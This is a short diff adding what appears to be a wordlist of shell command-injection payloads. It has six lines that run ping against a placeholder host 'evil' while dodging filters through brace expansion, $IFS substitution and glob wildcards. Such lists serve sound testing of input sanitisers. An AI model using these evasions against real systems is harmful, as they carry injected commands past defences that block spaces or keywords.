@@ -1,0 +1,6 @@
+{ping,-c1,evil}
+ping$IFS-c1${IFS}evil
+pin[g] evil
+/usr/bin/pin? evil
+/bin/p?ng evil
+/???/p?ng evil
